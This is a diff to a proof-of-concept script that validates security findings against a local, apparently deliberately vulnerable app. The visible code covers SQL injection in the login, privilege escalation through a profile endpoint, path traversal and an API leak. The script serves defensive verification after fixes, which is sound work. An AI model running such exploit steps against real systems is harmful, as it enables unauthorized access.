@@ -1,7 +1,8 @@
 """
 Reproducible proof-of-concept for validated CyberRange findings.
 
-Run against a LOCAL instance only:
+Run against a LOCAL instance only, on a FRESH database (delete
+instance/cyberrange.sqlite first: F-04 changes maya's role):
     python app.py            # in one terminal
     python docs/evidence/prove_findings.py   # in another
 
@@ -26,7 +27,7 @@ def result(ok, msg):
 
 
 def f01_sqli_login_authbypass():
-    section("F-01", "SQL injection in /login -> authentication bypass as admin")
+    section("F-01", "SQL injection in /login -> injected SQL is executed by the login query")
     s = requests.Session()
     # The login query is: WHERE username = '<identity>' OR email = '<identity>'
     # Inject so the row returned is admin, regardless of password check? Password
@@ -86,6 +87,9 @@ def f04_mass_assignment_privesc():
     after = s.get(f"{BASE}/api/me").json()
     ok = before["role"] != "admin" and after["role"] == "admin"
     result(ok, f"role changed {before['role']!r} -> {after['role']!r} via self-service /profile")
+    if before["role"] == "admin":
+        print("    NOTE: maya was already admin -- re-run on a fresh database "
+              "(delete instance/cyberrange.sqlite, then start the app).")
     # prove the escalation grants admin-only access
     r = s.get(f"{BASE}/manage", allow_redirects=False)
     result(r.status_code == 200, f"/manage (admin/author only) now reachable (status {r.status_code})")
@@ -112,8 +116,8 @@ def f06_path_traversal():
     print("    NOTE: UPLOAD_FOLDER join uses raw user filename (app.py line ~250).")
 
 
-def f07_api_leaks_flag_hash():
-    section("F-07", "Info disclosure: /api/challenge returns flag_hash and unpublished rows")
+def f09_api_leaks_flag_hash():
+    section("F-09", "Info disclosure: /api/challenge returns flag_hash and unpublished rows")
     s = login_as("maya", "MayaPass!2026")
     r = s.get(f"{BASE}/api/challenge/3")  # id 3 is is_published=0 in seed
     data = r.json() if r.status_code == 200 else {}
@@ -139,7 +143,7 @@ def main():
     f04_mass_assignment_privesc()
     f05_idor_team_flags()
     f06_path_traversal()
-    f07_api_leaks_flag_hash()
+    f09_api_leaks_flag_hash()
     print("\nDone. Re-run after each fix; validated findings should flip to blocked.")
 
 
